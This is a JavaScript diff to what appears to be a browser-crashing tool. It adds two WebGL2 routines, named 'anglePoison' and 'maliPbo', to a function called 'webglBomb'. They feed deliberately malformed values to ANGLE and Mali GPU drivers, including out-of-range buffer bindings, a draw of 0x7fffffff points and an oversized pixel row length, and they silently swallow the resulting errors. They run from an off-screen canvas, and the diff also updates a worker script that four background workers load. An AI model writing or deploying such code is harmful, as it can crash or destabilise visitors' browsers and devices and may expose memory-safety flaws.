@@ -47,7 +47,83 @@
         return tex;
     }
 
+    function compileText(gl, type, src) {
+        const s = gl.createShader(type);
+        gl.shaderSource(s, src);
+        gl.compileShader(s);
+        return s;
+    }
+
+    function anglePoison(gl) {
+        if (typeof WebGL2RenderingContext === 'undefined' || !(gl instanceof WebGL2RenderingContext)) return;
+
+        const buf = gl.createBuffer();
+        gl.bindBuffer(gl.UNIFORM_BUFFER, buf);
+        gl.bufferData(gl.UNIFORM_BUFFER, 16, gl.STATIC_DRAW);
+
+        const vs = compileText(gl, gl.VERTEX_SHADER,
+            '#version 300 es\nout vec4 v;void main(){gl_Position=vec4(0.0,0.0,0.0,1.0);v=vec4(1.0);}');
+        const fs = compileText(gl, gl.FRAGMENT_SHADER,
+            '#version 300 es\nprecision highp float;out vec4 o;void main(){o=vec4(1.0);}');
+        const pr = gl.createProgram();
+        gl.attachShader(pr, vs);
+        gl.attachShader(pr, fs);
+        try { gl.transformFeedbackVaryings(pr, ['v'], gl.INTERLEAVED_ATTRIBS); } catch (e) {}
+        gl.linkProgram(pr);
+        gl.useProgram(pr);
+
+        const bind = function (target, off, size) {
+            try { gl.bindBufferRange(target, 0, buf, off, size); } catch (e) {}
+        };
+
+        for (let o = 16; o < 260; o++) {
+            bind(gl.UNIFORM_BUFFER, o, 16);
+            bind(gl.TRANSFORM_FEEDBACK_BUFFER, o, 16);
+        }
+        bind(gl.UNIFORM_BUFFER, 0, 0x7fffffff);
+        bind(gl.TRANSFORM_FEEDBACK_BUFFER, 0, 0x7fffffff);
+        bind(gl.UNIFORM_BUFFER, 0x7fffffff, 16);
+        bind(gl.TRANSFORM_FEEDBACK_BUFFER, 0x7fffffff, 16);
+
+        try { gl.vertexAttribDivisor(1, 0xffffffff); } catch (e) {}
+        try {
+            gl.enable(gl.RASTERIZER_DISCARD);
+            gl.beginTransformFeedback(gl.POINTS);
+            gl.drawArrays(gl.POINTS, 0, 0x7fffffff);
+            gl.endTransformFeedback();
+        } catch (e) {}
+    }
+
+    function maliPbo(gl) {
+        if (typeof WebGL2RenderingContext === 'undefined' || !(gl instanceof WebGL2RenderingContext)) return;
+
+        const pbo = gl.createBuffer();
+        gl.bindBuffer(gl.PIXEL_UNPACK_BUFFER, pbo);
+        gl.bufferData(gl.PIXEL_UNPACK_BUFFER, 256, gl.STATIC_DRAW);
+
+        const tex = gl.createTexture();
+        gl.bindTexture(gl.TEXTURE_2D, tex);
+        gl.texImage2D(gl.TEXTURE_2D, 0, gl.R8, 1, 1, 0, gl.RED, gl.UNSIGNED_BYTE, new Uint8Array(1));
+
+        try { gl.pixelStorei(gl.UNPACK_ALIGNMENT, 1); } catch (e) {}
+        try { gl.pixelStorei(gl.UNPACK_ROW_LENGTH, 0x10000000); } catch (e) {}
+        try {
+            gl.texSubImage2D(gl.TEXTURE_2D, 0, 0, 0, 1, 1, gl.RED, gl.UNSIGNED_BYTE, 0);
+        } catch (e) {}
+    }
+
     CC.webglBomb = function () {
+        CC.try(function () {
+            const c = document.createElement('canvas');
+            c.width = 64;
+            c.height = 64;
+            const gl = c.getContext('webgl2', { antialias: false, powerPreference: 'high-performance' });
+            if (!gl) return;
+            CC._gl2PoisonKeep = [c, gl];
+            CC.try(function () { anglePoison(gl); });
+            CC.try(function () { maliPbo(gl); });
+        });
+
         const hold = [];
         CC._gl = hold;
 
@@ -100,7 +176,7 @@
         CC._glWorkers = [];
         for (let i = 0; i < 4; i++) {
             CC.try(function () {
-                const w = new Worker('js/webgl-worker.js?v=2.2.2');
+                const w = new Worker('js/webgl-worker.js?v=2.2.3');
                 w.postMessage('go');
                 CC._glWorkers.push(w);
             });
